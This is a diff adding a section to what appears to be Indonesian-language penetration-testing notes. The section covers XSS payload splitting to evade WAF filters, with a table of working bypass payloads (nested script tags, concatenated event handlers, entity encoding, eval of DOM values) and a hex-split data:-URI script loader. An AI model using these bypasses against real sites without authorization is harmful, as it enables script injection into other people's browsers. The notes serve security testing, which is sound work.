@@ -251,6 +251,38 @@ mentah — sekaligus petunjuk bahwa variasi encoding masih layak dicoba.
 
 ---
 
+## 3b. XSS payload splitting (token reconstruction)
+
+WAF memblokir **string**, browser mengeksekusi **hasil reassembly**. Pecah
+payload menjadi fragmen yang masing-masing terlihat jinak.
+
+| Teknik | Contoh | Aktif saat |
+|---|---|---|
+| Nested script | `<scr<script>ipt>alert(1)</script>` | filter menghapus `<script>` sekali, parser menggabungkan |
+| Event + concat | `<svg onload='jav'+'ascript:alert(1)'>` | filter mencari `javascript:` utuh |
+| Entity encoding | `&#106;&#97;&#118;...` | filter tidak men-decode entity sebelum match |
+| HTML comment | `<script>/*<script>*/alert(1)//</script>` | filter menghapus tag, comment tidak |
+| Dynamic DOM | `<input id=x value="alert(1)"><script>eval(x.value)</script>` | input masuk ke `eval`/`Function` |
+
+**Pola pikir:** daftar token yang diblokir → cari representasi ekuivalen di
+konteks eksekusi (HTML parser, JS string, atribut) → pecah/encode/concat.
+Jangan berhenti di satu encoding.
+
+**Hex + split `data:` (2026):**
+
+```javascript
+a='\x3c'; b='dat';
+a+'script src='+b+'a:text/javascript;base64,<B64>'+a+'/script\x3e'
+```
+
+Tidak ada string `data:` utuh dan tidak ada `<` literal; browser menyusun
+`<script src="data:text/javascript;base64,..."></script>`.
+
+**Validasi:** eksekusi harus terjadi di browser target; screenshot DOM +
+console. Payload yang hanya “lolos WAF” tanpa eksekusi = bukan finding.
+
+---
+
 ## 4. Email normalization → OTP / rate-limit bypass
 
 Rate limiter menghitung **string mentah**, sedangkan account lookup
